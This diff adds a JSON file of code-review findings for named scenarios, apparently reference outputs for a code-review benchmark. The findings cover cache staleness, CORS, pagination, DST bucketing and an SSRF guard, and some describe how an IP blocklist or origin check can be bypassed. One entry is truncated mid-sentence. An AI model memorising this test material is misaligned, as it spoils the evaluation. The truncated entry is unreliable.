@@ -1,0 +1,775 @@
+{
+ "cache-invalidation-bulk-path": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/catalog/service.ts\n",
+    "issue_header": "Stale Cache\n",
+    "issue_content": "`bulkUpdatePrices` writes new prices to the database but never touches the cache, while `getProduct` serves from `cacheGet` with a 3600s TTL. Any product read after a bulk price update returns the old `priceCents` for up to an hour. The newly added `invalidateMany` in `cache.ts` is exported but never called, which suggests this step was simply missed. Call `await invalidateMany(ids)` after the UPDATE (and add `invalidateMany` to the `./cache` import at the top of the file) so the affected entries are dropped.\n",
+    "start_line": 58,
+    "end_line": 59,
+    "existing_code": "log.info({ requested: changes.length, updated: rowCount }, 'bulk price update applied')\nreturn rowCount\n",
+    "improved_code": "await invalidateMany(ids)\nlog.info({ requested: changes.length, updated: rowCount }, 'bulk price update applied')\nreturn rowCount\n"
+   },
+   {
+    "relevant_file": "src/catalog/pricing.ts\n",
+    "issue_header": "Missing Upper Bound\n",
+    "issue_content": "`priceCents` is only checked for being a non-negative integer, but the bulk update casts the parameter to `$2::int[]`, a 4-byte Postgres integer. A payload containing e.g. `{\"id\": \"...\", \"priceCents\": 5000000000}` (easy to produce when a client sends a wrong unit or a total instead of a unit price) passes validation and then fails in Postgres with \"integer out of range\", surfacing as a 500 instead of a 400. Add an upper bound check so the error is reported as a validation failure.\n",
+    "start_line": 23,
+    "end_line": 25,
+    "existing_code": "if (!Number.isInteger(priceCents) || priceCents < 0) {\n  throw new BulkPriceError(`invalid price for ${id}`)\n}\n",
+    "improved_code": "if (!Number.isInteger(priceCents) || priceCents < 0 || priceCents > 2147483647) {\n  throw new BulkPriceError(`invalid price for ${id}`)\n}\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "clean-ci-quoted-shell": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "scripts/deploy.sh\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "`build()` and `stage()` both work off the current working directory (`npm ci`, `npm run build`, and\n`rsync -a ... ./`), so the script only behaves correctly when it is invoked from the repository root.\n`SCRIPT_DIR` is computed at the top of the file but is used solely to locate `lib/log.sh`. Invoking the\nscript from a subdirectory, or from a cron job / CI runner whose working directory is not the repo root,\nmakes `"
+   }
+  ]
+ },
+ "clean-cors-url-parse": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "apps/gateway/src/config.ts\n",
+    "issue_header": "Dropped Env Var\n",
+    "issue_content": "The variable feeding the origin allowlist was renamed from `CORS_ORIGINS` to `CORS_DEV_ORIGINS`, and the value is now discarded entirely when `NODE_ENV=production`. A deployment that still sets `CORS_ORIGINS` will silently lose those origins: requests from them get no `Access-Control-Allow-Origin` header and fail in the browser, with nothing reported at startup. If the rename is intentional, read the old variable as a fallback or call it out in the release notes.\n",
+    "start_line": 5,
+    "end_line": 13,
+    "existing_code": "// Extra origins for local development only, never honoured in production.\ndevOrigins: new Set<string>(\n  process.env.NODE_ENV === 'production'\n    ? []\n    : (process.env.CORS_DEV_ORIGINS ?? '')\n        .split(',')\n        .map((origin) => origin.trim())\n        .filter(Boolean),\n),\n",
+    "improved_code": "// Extra origins for local development only, never honoured in production.\n// CORS_ORIGINS is still read so existing deployments keep working during migration.\ndevOrigins: new Set<string>(\n  process.env.NODE_ENV === 'production'\n    ? []\n    : [process.env.CORS_DEV_ORIGINS, process.env.CORS_ORIGINS]\n        .flatMap((value) => (value ?? '').split(','))\n        .map((origin) => origin.trim())\n        .filter(Boolean),\n),\n"
+   },
+   {
+    "relevant_file": "apps/gateway/src/config.ts\n",
+    "issue_header": "Invalid Max Age\n",
+    "issue_content": "`Number(process.env.CORS_MAX_AGE ?? 600)` yields `NaN` when the variable holds a non-numeric value (e.g. `CORS_MAX_AGE=10m`), which is then stringified into `Access-Control-Max-Age: NaN` by the cors middleware. Browsers discard an unparseable max-age, so preflight caching is silently turned off. An empty value (`CORS_MAX_AGE=`) yields `0` for the same reason. Validate the value and fall back to the default.\n",
+    "start_line": 14,
+    "end_line": 14,
+    "existing_code": "corsMaxAgeSeconds: Number(process.env.CORS_MAX_AGE ?? 600),\n",
+    "improved_code": "corsMaxAgeSeconds: /^\\d+$/.test(process.env.CORS_MAX_AGE ?? '')\n  ? Number(process.env.CORS_MAX_AGE)\n  : 600,\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "clean-money-integer-cents": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/billing/money.ts\n",
+    "issue_header": "Validation Gap\n",
+    "issue_content": "`sumCents` only asserts the final total, so the individual amounts are never validated. A line with a negative `qty` (credit/refund) or a fractional `qty` produces a negative or fractional `netCents` that is silently accepted as long as the sum happens to look like a safe integer: `sumCents([-100, 300])` returns 200, and in `buildInvoice` a fractional `qty` yields a line `netCents` such as 2998.5 that is serialized into the invoice JSON while the total still passes the check. This defeats the module's stated invariant that every amount is a non-negative safe integer.\n",
+    "start_line": 29,
+    "end_line": 33,
+    "existing_code": "export function sumCents(values: number[]): number {\n  const total = values.reduce((sum, value) => sum + value, 0)\n  assertCents(total)\n  return total\n}\n",
+    "improved_code": "export function sumCents(values: number[]): number {\n  for (const value of values) {\n    assertCents(value)\n  }\n  const total = values.reduce((sum, value) => sum + value, 0)\n  assertCents(total)\n  return total\n}\n"
+   },
+   {
+    "relevant_file": "src/billing/invoice.ts\n",
+    "issue_header": "Bound Inconsistency\n",
+    "issue_content": "`totalCents` is the only amount never checked against `MAX_CENTS`. `buildInvoice` accepts a net up to `MAX_CENTS` (1e12) and then adds VAT on top, so once the net exceeds roughly 8.2e11 cents the total is above `MAX_CENTS`, and `describeInvoice` -> `formatCents` -> `assertCents` throws a RangeError. On `GET /orders/:id/invoice` that turns a legitimately built invoice into a 500 instead of a response. The trigger is narrow (very large single orders), but the validity bound is applied to net and VAT and not to the total they produce.\n",
+    "start_line": 29,
+    "end_line": 36
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "clean-python-list-materialised": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "reports/export_invoices.py\n",
+    "issue_header": "Stale Chunks\n",
+    "issue_content": "The export writes `invoices-001.csv`, `invoices-002.csv`, ... into `target_dir` but never removes files left over from a previous run. Re-running with a larger `chunk_size`, after adding statuses to `skip_status`, or after the dump shrinks produces fewer chunks than before, so the trailing files (e.g. `invoices-007.csv`) stay behind. An accounting import that globs `invoices-*.csv` will then import those stale rows as if they were current. Previously this could not happen because a single target file was truncated on every run.\n",
+    "start_line": 42,
+    "end_line": 47,
+    "existing_code": "target_dir.mkdir(parents=True, exist_ok=True)\nwritten: list[Path] = []\nfor number, chunk in enumerate(chunked(rows, options.chunk_size), start=1):\n    path = target_dir / f\"invoices-{number:03d}.csv\"\n    write_chunk(path, chunk, options.columns)\n    written.append(path)\n",
+    "improved_code": "target_dir.mkdir(parents=True, exist_ok=True)\nfor stale in target_dir.glob(\"invoices-*.csv\"):\n    stale.unlink()\nwritten: list[Path] = []\nfor number, chunk in enumerate(chunked(rows, options.chunk_size), start=1):\n    path = target_dir / f\"invoices-{number:03d}.csv\"\n    write_chunk(path, chunk, options.columns)\n    written.append(path)\n"
+   },
+   {
+    "relevant_file": "reports/export_invoices.py\n",
+    "issue_header": "No Memory Gain\n",
+    "issue_content": "`read_rows` was converted to a generator specifically to yield rows one at a time, but `select_rows` immediately collects every surviving row into a list, so the whole dump is still resident in memory. For a multi-million-row dump the peak memory is the same as the old list-based `read_rows`, and the streaming only helps if the caller consumes `read_rows` lazily. Note that `chunked` is typed against `Sequence` and calls `len()`, so making the pipeline truly streaming requires `chunked` to accept an `Iterable` as well.\n",
+    "start_line": 40,
+    "end_line": 40
+   },
+   {
+    "relevant_file": "reports/export_invoices.py\n",
+    "issue_header": "Filename Ordering\n",
+    "issue_content": "Chunk filenames are zero-padded to three digits, which caps the scheme at 999 files. With the default `chunk_size` of 5000 that means dumps above roughly 5 million rows produce `invoices-1000.csv`, which sorts before `invoices-999.csv` lexicographically, so any consumer that sorts the directory listing (or concatenates in sorted order) will process the chunks out of order.\n",
+    "start_line": 45,
+    "end_line": 45
+   }
+  ]
+ },
+ "clean-rn-hooks-refactor": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/screens/OrdersScreen.tsx\n",
+    "issue_header": "Silent Failures\n",
+    "issue_content": "`useOrders` now tracks an `error` state, but `OrdersScreen` only destructures `orders`, `loading`, `hasMore` and `reload`, so the error is never rendered. When a request fails (e.g. offline), the user sees an empty or stale list with only the spinner disappearing and no message or retry affordance. Surface `error` (for example via `ListEmptyComponent` or a `Text` above the list) so failures are visible.\n",
+    "start_line": 18,
+    "end_line": 18
+   },
+   {
+    "relevant_file": "src/screens/OrdersScreen.tsx\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "`onEndReached` can be invoked more than once before `loading` flips to `true` (the flag is only set after the effect re-runs and commits). Because the page is now advanced with a functional update, each invocation increments it, so two rapid calls move from page 1 straight to page 3 and page 2 is never fetched — the list silently skips a block of orders. The previous `setPage(page + 1)` form was idempotent for repeated calls within the same render. Guarding with a ref of the last requested page makes repeated calls harmless.\n",
+    "start_line": 26,
+    "end_line": 30,
+    "existing_code": "const onEndReached = useCallback(() => {\n  if (!loading && hasMore) {\n    setPage((current) => current + 1)\n  }\n}, [loading, hasMore])\n",
+    "improved_code": "const lastRequestedPage = useRef(0)\nconst onEndReached = useCallback(() => {\n  if (loading || !hasMore || lastRequestedPage.current === page) {\n    return\n  }\n  lastRequestedPage.current = page\n  setPage((current) => current + 1)\n}, [loading, hasMore, page])\n"
+   },
+   {
+    "relevant_file": "src/hooks/useOrders.ts\n",
+    "issue_header": "Stale Results\n",
+    "issue_content": "The accumulated list is only replaced when `page === 1`; otherwise incoming pages are merged into whatever is already there. The hook does not own `page`, so a caller that changes `customerId` or `status` while `page > 1` (the doc comment claims customer/status changes are handled) fetches page N of the new query and merges it onto the previous query's orders, mixing two different result sets. Reset `orders` when the customer/status key changes. Note this also requires adding `useRef` to the `react` import.\n",
+    "start_line": 32,
+    "end_line": 34,
+    "existing_code": "useEffect(() => {\n  const controller = new AbortController()\n  setState((prev) => ({ ...prev, loading: true, error: null }))\n",
+    "improved_code": "const queryKey = `${customerId}|${status}`\nconst lastQueryKey = useRef(queryKey)\n\nuseEffect(() => {\n  const controller = new AbortController()\n  const keyChanged = lastQueryKey.current !== queryKey\n  if (keyChanged) {\n    lastQueryKey.current = queryKey\n  }\n  setState((prev) => ({\n    ...prev,\n    orders: keyChanged ? [] : prev.orders,\n    loading: true,\n    error: null,\n  }))\n"
+   },
+   {
+    "relevant_file": "src/hooks/useOrders.test.ts\n",
+    "issue_header": "Weak Assertion\n",
+    "issue_content": "`INITIAL.hasMore` is `true`, so this `waitFor` passes immediately without the first page having loaded. The test therefore rerenders to page 2 before the page-1 response is guaranteed to be applied, and the outcome depends on microtask timing rather than on the hook's behaviour. Waiting for the actual first-page data makes the \"appends later pages\" scenario deterministic.\n",
+    "start_line": 53,
+    "end_line": 53,
+    "existing_code": "await waitFor(() => expect(result.current.hasMore).toBe(true))\n",
+    "improved_code": "await waitFor(() => expect(result.current.orders).toHaveLength(PAGE_SIZE))\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "clean-sort-whitelist": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/orders/routes.ts\n",
+    "issue_header": "Re-thrown Error\n",
+    "issue_content": "The new catch block only converts `FilterError` into a response; every other failure (for example a DB error from `listOrders`, or a connection timeout) is re-thrown from an `async` handler. Under Express 4 a rejected promise from an async handler is not routed to error middleware, so the client never receives a response and the rejection surfaces at process level (a crash on Node >= 15 with the default `--unhandled-rejections=throw`). Trigger: any query that passes validation but fails at the database layer.\n",
+    "start_line": 20,
+    "end_line": 20,
+    "existing_code": "throw error\n",
+    "improved_code": "res.status(500).json({ error: 'internal error' })\n"
+   },
+   {
+    "relevant_file": "src/orders/repository.ts\n",
+    "issue_header": "Exclusive Upper Bound\n",
+    "issue_content": "`to` is applied as a strict upper bound (`<`) while `from` is inclusive (`>=`). Since `parseDate` accepts date-only strings such as `2024-01-01` (parsed as midnight), a client asking for a single day with `?from=2024-01-01&to=2024-01-01` gets an empty range and therefore zero rows, with no error to indicate the mistake. Either document the half-open interval or normalize a date-only `to` to the start of the following day.\n",
+    "start_line": 17,
+    "end_line": 19
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "clean-ssrf-guarded-webhook": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "apps/api/src/jobs/redeliver-webhooks.ts\n",
+    "issue_header": "Batch Aborts On First Throw\n",
+    "issue_content": "`redeliverPending` awaits `deliver(delivery)` in a plain loop with no error isolation. `deliver` only guards `safeFetch` and the two DB writes with its own try/catch, but if `scheduleRetry` (called from the catch block) or `markFailed` itself rejects — e.g. a transient connection error or a constraint violation on one row — the exception escapes `deliver` and aborts the whole batch, so every remaining delivery in the selected batch is silently skipped until the next run.\n",
+    "start_line": 91,
+    "end_line": 93,
+    "existing_code": "for (const delivery of batch) {\n  await deliver(delivery)\n}\n",
+    "improved_code": "for (const delivery of batch) {\n  try {\n    await deliver(delivery)\n  } catch (error) {\n    logger.warn({ deliveryId: delivery.id, err: error }, 'redelivery step failed')\n  }\n}\n"
+   },
+   {
+    "relevant_file": "apps/api/src/jobs/redeliver-webhooks.ts\n",
+    "issue_header": "Duplicate Delivery\n",
+    "issue_content": "`nextBatch` selects rows that are `pending` with `next_attempt_at <= now()` but never claims them: there is no `FOR UPDATE SKIP LOCKED`, no status transition to an in-flight state, and `next_attempt_at` is only pushed forward after the fetch completes. A delivery that takes up to the 10s timeout stays selectable for that entire window, so an overlapping run (scheduler interval shorter than the batch duration, or more than one API replica) picks up the same rows and POSTs the same payload twice. The absolute `attempts = $2::int` write in `scheduleRetry` also loses updates when two runs process the same row concurrently.\n",
+    "start_line": 21,
+    "end_line": 32
+   },
+   {
+    "relevant_file": "apps/api/src/jobs/redeliver-webhooks.ts\n",
+    "issue_header": "Misclassified Failure\n",
+    "issue_content": "`markDelivered` and `scheduleRetry` are called inside the same `try` as `safeFetch`, so a database error while recording a successful 2xx is caught by the generic handler and treated as a delivery failure: it logs \"webhook redelivery failed\" and calls `scheduleRetry`, which resets the row to `pending` with `attempts + 1`. The customer therefore receives the same event again even though their endpoint already accepted it, and `last_error` ends up holding a DB message rather than an HTTP status. The status-recording writes should happen outside the block whose failure means \"the delivery failed\".\n",
+    "start_line": 62,
+    "end_line": 87
+   },
+   {
+    "relevant_file": "apps/api/src/integrations/safe-fetch.ts\n",
+    "issue_header": "IPv6 Blocklist Gaps\n",
+    "issue_content": "`isBlockedV6` only rejects `::`, `::1`, the two `::ffff:` textual forms, ULA (`fc00::/7`) and link-local (`fe80::/10`); everything else falls through as public. That lets through prefixes that carry an embedded IPv4 payload: NAT64 `64:ff9b::/32` (e.g. `64:ff9b::a00:1` maps to 10.0.0.1) and 6to4 `2002::/16` (e.g. `2002:0a00:0001::`), plus site-local `fec0::/10`. On a host with NAT64 or 6to4 configured, a customer-supplied hostname resolving to one of these is accepted and can reach an internal service, defeating the SSRF check. The IPv4-mapped detection is also prefix-text based, so the fully expanded form `0:0:0:0:0:ffff:a9fe:a9fe` is not recognised as 169.254.169.254.\n",
+    "start_line": 42,
+    "end_line": 61
+   },
+   {
+    "relevant_file": "apps/api/src/integrations/safe-fetch.ts\n",
+    "issue_header": "IPv4 Blocklist Gaps\n",
+    "issue_content": "`isBlockedV4` omits `192.0.0.0/24` (IANA protocol assignments, includes 192.0.0.0/192.0.0.1) and `198.18.0.0/15` (benchmarking, commonly used for internal/infra addressing in cloud and container networks). A webhook URL pointing at `http://198.18.0.25/` or `http://192.0.0.1/` passes the check and is fetched, which contradicts the stated intent that anything that is not plain public unicast is blocked.\n",
+    "start_line": 30,
+    "end_line": 39,
+    "existing_code": "return (\n  a === 0 ||\n  a === 10 ||\n  a === 127 ||\n  (a === 100 && b >= 64 && b <= 127) ||\n  (a === 169 && b === 254) ||\n  (a === 172 && b >= 16 && b <= 31) ||\n  (a === 192 && b === 168) ||\n  a >= 224\n)\n",
+    "improved_code": "return (\n  a === 0 ||\n  a === 10 ||\n  a === 127 ||\n  (a === 100 && b >= 64 && b <= 127) ||\n  (a === 169 && b === 254) ||\n  (a === 172 && b >= 16 && b <= 31) ||\n  (a === 192 && (b === 0 || b === 168)) ||\n  (a === 198 && (b === 18 || b === 19)) ||\n  a >= 224\n)\n"
+   }
+  ],
+  "security_concerns": "SSRF filtering gaps: the IPv6 blocklist in `isBlockedV6` only rejects `::`, `::1`, the compressed `::ffff:` mapped forms, ULA `fc00::/7` and link-local `fe80::/10`. Addresses that embed an IPv4 payload under other prefixes — NAT64 `64:ff9b::/32` (e.g. `64:ff9b::a00:1` = 10.0.0.1) and 6to4 `2002::/16` (e.g. `2002:0a00:0001::`) — as well as site-local `fec0::/10` are treated as public, so a customer-chosen hostname resolving to one of them can reach internal services. `isBlockedV4` likewise allows `192.0.0.0/24` and `198.18.0.0/15`. The rest of the design is sound: protocol and credential checks in `parseTarget`, all-resolved-addresses-must-be-public in `resolvePublicAddress`, connection pinning via the custom `lookup` (no second resolution), `redirect: 'manual'`, and a bounded body read. No secrets are exposed — the webhook test endpoint echoes at most 500 characters of the target's own response body to the authenticated caller, and `UnsafeTargetError` messages only contain the hostname.\n"
+ },
+ "clean-upsert-membership": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/db/migrations/0021_memberships_unique.ts\n",
+    "issue_header": "Migration Failure\n",
+    "issue_content": "The unique index is created without first removing pre-existing duplicates. The previous `acceptInvite`\ninserted into `memberships` with a plain `INSERT` and only checked the org-wide seat count, so a user who\naccepted two invitations for the same org (or accepted while already a member) could end up with two rows\nfor the same `(org_id, user_id)`. On any database that contains such a row, this migration aborts with a\nunique-violation error and the deploy is stuck. Deduplicate before creating the index.\n",
+    "start_line": 3,
+    "end_line": 5,
+    "existing_code": "export async function up(db: Db): Promise<void> {\n  await db.query('CREATE UNIQUE INDEX IF NOT EXISTS memberships_org_user_key ON memberships (org_id, user_id)')\n}\n",
+    "improved_code": "export async function up(db: Db): Promise<void> {\n  await db.query(\n    `DELETE FROM memberships m USING memberships d\n      WHERE m.org_id = d.org_id AND m.user_id = d.user_id AND m.ctid > d.ctid`,\n  )\n  await db.query('CREATE UNIQUE INDEX IF NOT EXISTS memberships_org_user_key ON memberships (org_id, user_id)')\n}\n"
+   },
+   {
+    "relevant_file": "src/db/migrations/0021_memberships_unique.ts\n",
+    "issue_header": "Write Blocking\n",
+    "issue_content": "A plain `CREATE UNIQUE INDEX` takes a lock that blocks all writes to `memberships` for the duration of the\nbuild. This only matters once the table is large (hundreds of thousands of rows), but on such a table the\nwhole membership write path stalls until the index finishes. `CREATE UNIQUE INDEX CONCURRENTLY` avoids the\nblock, provided the migration runner does not wrap this migration in an explicit transaction.\n",
+    "start_line": 4,
+    "end_line": 4
+   },
+   {
+    "relevant_file": "src/teams/accept-invite.ts\n",
+    "issue_header": "Wrong Role\n",
+    "issue_content": "When the user is already a member, the outcome still reports `role: invite.role`, but `reserveSeat` keeps the\nexisting membership row untouched. A user who is a `viewer` and accepts an `admin` invitation gets\n`alreadyMember: true` together with `role: 'admin'`, so any caller that uses the returned role to grant\npermissions or render UI will disagree with what is actually stored in `memberships`. Either return the role\nof the existing membership or update the membership to the invited role.\n",
+    "start_line": 29,
+    "end_line": 29
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "cors-regex-unanchored": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/http/cors.ts\n",
+    "issue_header": "Origin Bypass\n",
+    "issue_content": "`ORIGIN_PATTERN` is anchored at the start but has no end anchor, so any origin whose host merely starts with `example.com` is accepted. An attacker-controlled host such as `https://example.com.evil.io` (or `https://example.com.attacker.net`) passes the test and gets `Access-Control-Allow-Origin` reflected together with `Access-Control-Allow-Credentials: true`, letting that site read authenticated responses. The same pattern also rejects legitimate multi-level subdomains like `https://a.b.example.com` because the subdomain group is optional-and-single (`?`). Anchoring with `$` and using `*` fixes both.\n",
+    "start_line": 5,
+    "end_line": 5,
+    "existing_code": "const ORIGIN_PATTERN = /^https:\\/\\/([a-z0-9-]+\\.)?example\\.com/\n",
+    "improved_code": "const ORIGIN_PATTERN = /^https:\\/\\/([a-z0-9-]+\\.)*example\\.com$/\n"
+   },
+   {
+    "relevant_file": "src/http/cors.ts\n",
+    "issue_header": "Dev Origins In Prod\n",
+    "issue_content": "`isAllowedOrigin` consults `config.devOrigins` unconditionally, with no environment check, even though the config key (`CORS_DEV_ORIGINS`) and the field name imply development-only values. If that variable is left set in a production deployment (shared env file, copied `.env`), plain-HTTP origins such as `http://localhost:5173` are allowed with credentials in production.\n",
+    "start_line": 9,
+    "end_line": 14,
+    "existing_code": "export function isAllowedOrigin(origin: string): boolean {\n  if (config.devOrigins.includes(origin)) {\n    return true\n  }\n  return ORIGIN_PATTERN.test(origin)\n}\n",
+    "improved_code": "export function isAllowedOrigin(origin: string): boolean {\n  if (config.env !== 'production' && config.devOrigins.includes(origin)) {\n    return true\n  }\n  return ORIGIN_PATTERN.test(origin)\n}\n"
+   },
+   {
+    "relevant_file": "src/http/cors.ts\n",
+    "issue_header": "Vary Overwrite\n",
+    "issue_content": "`res.setHeader('Vary', 'Origin')` replaces any existing `Vary` value instead of appending. If a later middleware sets `Vary` via `setHeader` (for example `compression` setting `Vary: Accept-Encoding`), the `Origin` token is dropped and a shared cache can serve one origin's credentialed response to a different origin. `res.vary('Origin')` appends and de-duplicates. Note the test helper in `test/http/cors.test.ts` builds a fake `Response` with only `setHeader`, so it would need a `vary` stub for this change.\n",
+    "start_line": 18,
+    "end_line": 18,
+    "existing_code": "res.setHeader('Vary', 'Origin')\n",
+    "improved_code": "res.vary('Origin')\n"
+   }
+  ],
+  "security_concerns": "CORS origin validation: `ORIGIN_PATTERN` in `src/http/cors.ts` lacks an end anchor, so hosts that only start with `example.com` (e.g. `https://example.com.evil.io`) are treated as trusted and receive `Access-Control-Allow-Origin` plus `Access-Control-Allow-Credentials: true`, allowing a foreign site to read authenticated API responses. Additionally, `config.devOrigins` is honored in every environment, so a leftover `CORS_DEV_ORIGINS` value in production permits non-HTTPS origins. No secrets or injection-prone queries are introduced by this diff.\n"
+ },
+ "cursor-equal-timestamps": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/feed/import.ts\n",
+    "issue_header": "Duplicate Timestamps\n",
+    "issue_content": "Every imported row now gets the same `created_at` (`importedAt`), replacing the per-row `now()` of the previous code. Because the new feed pagination filters with `created_at < cursor`, an import of e.g. 1000 historic events produces one page of 30 items and then an empty result set: all remaining rows share the cursor timestamp and are never returned. Either carry the source timestamp through `NewActivity`, or spread the values so imported rows are strictly ordered, e.g.:\n",
+    "start_line": 16,
+    "end_line": 16,
+    "existing_code": "values.push(item.orgId, item.actorId, item.verb, item.target, importedAt)\n",
+    "improved_code": "values.push(item.orgId, item.actorId, item.verb, item.target, new Date(Date.parse(importedAt) - (start + index)).toISOString())\n"
+   },
+   {
+    "relevant_file": "src/feed/repository.ts\n",
+    "issue_header": "Keyset Gap\n",
+    "issue_content": "The keyset predicate only compares `created_at`, while the ordering is `created_at DESC, id DESC`. Any row whose `created_at` equals the last row of the previous page is skipped (it is not `< cursor`), and rows equal to the cursor that were not yet returned are lost. This is guaranteed for bulk-imported data (single shared timestamp) and possible for live data written in the same transaction/millisecond. Break the tie on `id` as well; this requires the cursor to carry the row id alongside the timestamp.\n",
+    "start_line": 24,
+    "end_line": 27,
+    "existing_code": "const { rows } = await db.query(\n  `SELECT ${COLUMNS} FROM activities WHERE org_id = $1 AND created_at < $2 ORDER BY created_at DESC, id DESC LIMIT $3`,\n  [orgId, before, limit],\n)\n",
+    "improved_code": "const { rows } = await db.query(\n  `SELECT ${COLUMNS} FROM activities WHERE org_id = $1 AND (created_at, id) < ($2, $3) ORDER BY created_at DESC, id DESC LIMIT $4`,\n  [orgId, before.createdAt, before.id, limit],\n)\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "dst-day-boundary": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/reports/usage.ts\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "`dayBuckets` advances the cursor by a fixed 24 hours instead of to the next local midnight, so buckets drift out of alignment on DST transition days. For Europe/Rome on 2026-03-29 (23h day) the bucket labelled `2026-03-29` ends at 01:00 local on 2026-03-30, and the bucket labelled `2026-03-30` starts at 01:00 local, so usage between 00:00 and 01:00 local on the 30th is attributed to the 29th. On 2026-10-25 (25h day) the reverse happens: the last hour of the 25th is counted in the `2026-10-26` bucket. The added tests only cover January, where no transition occurs, so they do not catch this.\n",
+    "start_line": 36,
+    "end_line": 40,
+    "existing_code": "let cursor = startOfLocalDay(from, timeZone)\nwhile (cursor < to) {\n  const start = cursor\n  cursor = new Date(cursor.getTime() + 24 * 60 * 60 * 1000)\n  buckets.push({ day: localDateKey(start, timeZone), start, end: cursor, units: 0 })\n",
+    "improved_code": "let cursor = startOfLocalDay(from, timeZone)\nwhile (cursor < to) {\n  const start = cursor\n  cursor = startOfLocalDay(new Date(start.getTime() + 12 * 60 * 60 * 1000), timeZone)\n  buckets.push({ day: localDateKey(start, timeZone), start, end: cursor, units: 0 })\n"
+   },
+   {
+    "relevant_file": "src/reports/usage.ts\n",
+    "issue_header": "Performance\n",
+    "issue_content": "Each returned row triggers a linear `buckets.find` scan. For a customer requesting a year of daily usage (365 buckets) with tens of thousands of events this is tens of millions of comparisons, and the cost grows with the requested span since `parseRange` puts no cap on it. Keying the buckets by day and looking the row up in a map makes this O(rows) and is also exact.\n",
+    "start_line": 57,
+    "end_line": 62,
+    "existing_code": "for (const row of result.rows as UsageRow[]) {\n  const bucket = buckets.find((b) => row.occurred_at >= b.start && row.occurred_at < b.end)\n  if (bucket) {\n    bucket.units += row.units\n  }\n}\n",
+    "improved_code": "const byDay = new Map(buckets.map((b) => [b.day, b]))\nfor (const row of result.rows as UsageRow[]) {\n  const bucket = byDay.get(localDateKey(row.occurred_at, timeZone))\n  if (bucket) {\n    bucket.units += row.units\n  }\n}\n"
+   },
+   {
+    "relevant_file": "src/reports/timezone.ts\n",
+    "issue_header": "Edge Case\n",
+    "issue_content": "The two-pass offset correction assumes local midnight exists on the requested day. In zones where the DST shift happens at midnight (e.g. America/Havana, America/Santiago) midnight is skipped, and the second pass lands on an instant whose local date is the previous day, so `startOfLocalDay` returns a value one hour off and `localDateKey` labels the bucket with the wrong day. Only affects customers whose stored timezone is such a zone.\n",
+    "start_line": 45,
+    "end_line": 50,
+    "existing_code": "export function startOfLocalDay(at: Date, timeZone: string): Date {\n  const p = partsAt(at, timeZone)\n  const wallMidnight = Date.UTC(p.year, p.month - 1, p.day)\n  let instant = wallMidnight - zoneOffsetMs(new Date(wallMidnight), timeZone)\n  instant = wallMidnight - zoneOffsetMs(new Date(instant), timeZone)\n  return new Date(instant)\n",
+    "improved_code": "export function startOfLocalDay(at: Date, timeZone: string): Date {\n  const p = partsAt(at, timeZone)\n  const wallMidnight = Date.UTC(p.year, p.month - 1, p.day)\n  const target = `${p.year}-${String(p.month).padStart(2, '0')}-${String(p.day).padStart(2, '0')}`\n  let instant = wallMidnight - zoneOffsetMs(new Date(wallMidnight), timeZone)\n  instant = wallMidnight - zoneOffsetMs(new Date(instant), timeZone)\n  while (localDateKey(new Date(instant), timeZone) !== target) {\n    instant += 60 * 60 * 1000\n  }\n  return new Date(instant)\n"
+   },
+   {
+    "relevant_file": "src/routes/usage.ts\n",
+    "issue_header": "Unbounded Range\n",
+    "issue_content": "`parseRange` validates only that both dates parse and that `from < to`, so `/usage/daily?from=1900-01-01&to=2100-01-01` is accepted and builds roughly 73,000 buckets plus a query over the whole span in one request. A maximum span (or a default cap) would keep the endpoint's memory and query cost bounded.\n",
+    "start_line": 6,
+    "end_line": 13,
+    "existing_code": "function parseRange(query: Record<string, unknown>): { from: Date; to: Date } | null {\n  const from = new Date(String(query.from))\n  const to = new Date(String(query.to))\n  if (Number.isNaN(from.getTime()) || Number.isNaN(to.getTime()) || from >= to) {\n    return null\n  }\n  return { from, to }\n}\n",
+    "improved_code": "const MAX_RANGE_MS = 366 * 24 * 60 * 60 * 1000\n\nfunction parseRange(query: Record<string, unknown>): { from: Date; to: Date } | null {\n  const from = new Date(String(query.from))\n  const to = new Date(String(query.to))\n  if (Number.isNaN(from.getTime()) || Number.isNaN(to.getTime()) || from >= to) {\n    return null\n  }\n  if (to.getTime() - from.getTime() > MAX_RANGE_MS) {\n    return null\n  }\n  return { from, to }\n}\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "email-case-uniqueness": {
